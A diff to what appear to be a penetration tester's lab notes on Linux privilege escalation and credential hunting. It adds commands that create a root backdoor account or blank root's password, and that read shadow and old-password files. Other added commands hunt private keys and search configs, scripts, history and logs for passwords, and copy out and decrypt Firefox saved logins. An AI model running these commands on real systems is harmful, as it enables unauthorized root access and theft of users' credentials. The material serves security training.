@@ -682,7 +682,42 @@ echo 'hacker:$1$X$<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd   # UID 0 = ro
 su hacker                                 # password: pass123 → id → uid=0
 ```
 
-Readable `/etc/shadow` instead? Copy it out and crack it → [[credentials]].
+**Quicker variant:** delete root's `x` so root has **no password** (`root::0:0:…`). Back the file up first; it changes the real root account (note it for cleanup):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+cp /etc/passwd /tmp/passwd.bak
+# remove the x in root's line → empty password field
+sed -i 's/^root:x:/root::/' /etc/passwd
+# no password prompt
+su
+# afterwards: restore the original
+cp /tmp/passwd.bak /etc/passwd
+```
+
+> Adding your own UID-0 user (above) is cleaner: it doesn't touch the real root account.
+
+**Readable `/etc/shadow`?** Copy it out and crack it → [[john]] (Linux /etc/shadow). Reading a shadow line:
+
+```
+htb-student:$y$j9T$3QSBB6…f8Ms:18955:0:99999:7:::
+user        hash ($id$salt$hash)  last change · min · max · warn · inactive · expire
+```
+
+|Password field|Meaning|
+|---|---|
+|`$y$…` / `$6$…` / `$1$…`|A real hash → crack it (the `$id$` says which algorithm → [[credentials]] §3)|
+|`!` or `*` (or `!` in front of a hash)|**Locked**: no password login (SSH keys / Kerberos may still work)|
+|empty (`user::…`)|**No password** at all → `su user`|
+
+**Old passwords: `/etc/security/opasswd`.** PAM keeps users' previous passwords here to stop reuse. Root-only by default, but check: a readable copy gives old hashes (often weak **MD5 `$1$`**), and old passwords show the user's **pattern** (`Summer2023!` → try `Winter2026!`).
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+ls -la /etc/security/opasswd
+# user:UID:count:hash1,hash2,…
+cat /etc/security/opasswd
+```
 
 ---
 
@@ -703,8 +738,135 @@ sudo -l                                      # …and as a sudo password
 ```
 
 - **Password reuse is the norm** — a DB password is frequently also a system user's (or root's) password. Try it everywhere, including SSH from your box.
-- **Readable private key** (`/home/*/.ssh/id_rsa`, `/root/.ssh/id_rsa`) → copy it to your box, `chmod 600`, `ssh -i`. Full workflow → [[ssh]].
+- **Readable private key** (`/home/*/.ssh/id_rsa`, `/root/.ssh/id_rsa`) → copy it to your box, `chmod 600`, `ssh -i`. Full workflow → [[ssh]]. **Hunt keys and protected files** (keys have no fixed name, so search the content):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# private keys under ANY name (id_ed25519, backup.key, SSH.private…)
+grep -rlE '^-{5}BEGIN [A-Z0-9 ]*PRIVATE KEY-{5}$' /home /root /opt /var /etc /tmp 2>/dev/null
+# documents / archives / password databases worth cracking
+# (Word, Excel, PowerPoint incl. templates, OpenDocument, PDF, KeePass, archives)
+find / \( -name '*.kdbx' -o -name '*.zip' -o -name '*.7z' -o -name '*.rar' -o -name '*.doc*' -o -name '*.xls*' -o -name '*.xlt*' -o -name '*.ppt*' -o -name '*.pot*' -o -name '*.od?' -o -name '*.pdf' \) 2>/dev/null | grep -vE '^/(proc|sys|usr|snap)|/lib/|fonts|/share/'
+```
+
+Copy hits to your box. Encrypted key or protected file → [[john]] (`ssh2john` / `office2john` / `keepass2john`).
+
 - Where to hunt and how to crack what you find → [[credentials]].
+
+#### Credential hunting checklist (files · history · logs · browsers)
+
+**Think about the box's role first:** a web server → app configs and DB creds; a DB server → `my.cnf`, dumps; a desktop → browser, keyring, notes; a backup host → scripts with service passwords. Search there first.
+
+**1. Config files** (`.conf` · `.config` · `.cnf`) — list them, then only show the ones that mention a password:
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# config files outside the noisy system folders
+find / \( -name "*.conf" -o -name "*.config" -o -name "*.cnf" \) 2>/dev/null | grep -vE '^/(proc|sys|usr/share|usr/lib|snap)|/lib/|fonts|doc' > /tmp/confs.txt
+wc -l /tmp/confs.txt
+# lines with user/pass in them (comments skipped), file name in front
+xargs -a /tmp/confs.txt grep -HiE '^[^#;]*(user|pass|pwd)' 2>/dev/null
+```
+
+**2. Databases** (SQLite files, SQL dumps):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+find / \( -name "*.db" -o -name "*.sqlite*" -o -name "*.sql" \) 2>/dev/null | grep -vE '^/(proc|sys|usr|snap)|/lib/|cache/dictionaries'
+# open one: tables, then dump the users table
+sqlite3 <file.db> ".tables"
+sqlite3 <file.db> "select * from users;"
+```
+
+**3. Notes** (`.txt` or **no extension at all**):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+find /home /root /opt /var/www -type f \( -name "*.txt" -o ! -name "*.*" \) 2>/dev/null | grep -v '/\.'
+```
+
+**4. Scripts** (passwords hard-coded so they run unattended):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+find /home /opt /var /srv /usr/local /etc/cron* \( -name "*.sh" -o -name "*.py" -o -name "*.pl" -o -name "*.go" -o -name "*.jar" -o -name "*.c" \) 2>/dev/null | grep -vE '/lib/|site-packages|dist-packages'
+# then grep them
+grep -rliE 'pass|pwd|secret|token' /opt /home /usr/local/bin /etc/cron* 2>/dev/null
+```
+
+**5. Cron jobs** — the command line itself sometimes carries a password: `cat /etc/crontab; ls -la /etc/cron.*/` → §3.5.
+
+**6. History and shell startup files** (all users, if readable):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# last lines of every user's bash files (history, .bashrc, .bash_profile)
+tail -n 20 /home/*/.bash* /root/.bash* 2>/dev/null
+cat /home/*/.zsh_history /home/*/.mysql_history /home/*/.python_history 2>/dev/null
+```
+
+> Look for passwords **typed as arguments**: `mysql -u root -pS3cret`, `/tmp/api.py cry0l1t3 6mX4UP1eWH3HXK`, `sshpass -p …`, `curl -u user:pass`.
+
+**7. Logs** — readable as root or in the **`adm`** group (§3.1):
+
+|Log|Holds|
+|---|---|
+|`/var/log/auth.log` (Debian) · `/var/log/secure` (RHEL)|Logins, `sudo` commands, failed logins (sometimes a password typed into the username field)|
+|`/var/log/syslog` · `/var/log/messages`|General system / service activity|
+|`/var/log/apache2/` · `/var/log/httpd/` · `/var/log/nginx/`|Web requests (credentials in GET parameters)|
+|`/var/log/mysql*` · `/var/log/mail.log`|Service logs (DB / mail auth)|
+|`/var/log/cron`|Cron runs (script paths)|
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# sudo commands, logins, user/password changes across all logs (gz included)
+zgrep -iE 'COMMAND=|session opened|accepted|password changed|new user|failed password' /var/log/* 2>/dev/null | tail -50
+# password strings anywhere in the logs
+grep -riE 'pass(word)?=|pwd=' /var/log 2>/dev/null | head -50
+```
+
+**8. Browser saved passwords (Firefox)** — encrypted per user, but decryptable offline:
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# a profile with logins.json = saved logins
+ls -la /home/*/.mozilla/firefox/*/logins.json 2>/dev/null
+# copy the whole profile folder to your box (needs logins.json + key4.db) → [[file_transfers]]
+tar czf /tmp/ffprofile.tgz -C /home/<user>/.mozilla/firefox <profile>.default-release
+```
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+# firefox_decrypt (github.com/unode/firefox_decrypt) reads logins.json + key4.db
+tar xzf ffprofile.tgz
+python3 firefox_decrypt.py ./<profile>.default-release
+#   Website:  https://www.inlanefreight.com
+#   Username: 'cry0l1t3'
+#   Password: 'FzXUxJemKm6g2lGh'
+```
+
+> No master password set (the usual case) = decrypts straight away. If it asks for one, try passwords you've already found.
+
+**8b. Packet captures** — plaintext logins (FTP, HTTP, SNMP…) inside `.pcap` files:
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+find / \( -name "*.pcap" -o -name "*.pcapng" -o -name "*.cap" \) 2>/dev/null
+```
+
+→ copy to Kali, run Pcredz / Wireshark → [[credentials]] §1 _Network traffic_. Root on the box? You can also sniff live with `tcpdump` (same section).
+
+**9. Memory / keyrings** — root-only tools read passwords of logged-in desktop users and keyrings (GNOME Keyring, KWallet). Same category as the Windows tools in [[0.7 cred_harvesting]] §4.
+
+> **LaZagne (Linux)** — transfer the whole `Linux/` folder, run `python3 laZagne.py all` as user then root → [[lazagne]]
+> 
+> 📝 **mimipenguin — my lab steps** _(to fill in)_
+> 
+> - Get it onto the box:
+> - Run it:
+> - Reading the output:
+
+Every hit → creds table → try it with `su`, SSH, `sudo -l` and on other hosts (§3.7 above).
 
 ---
 
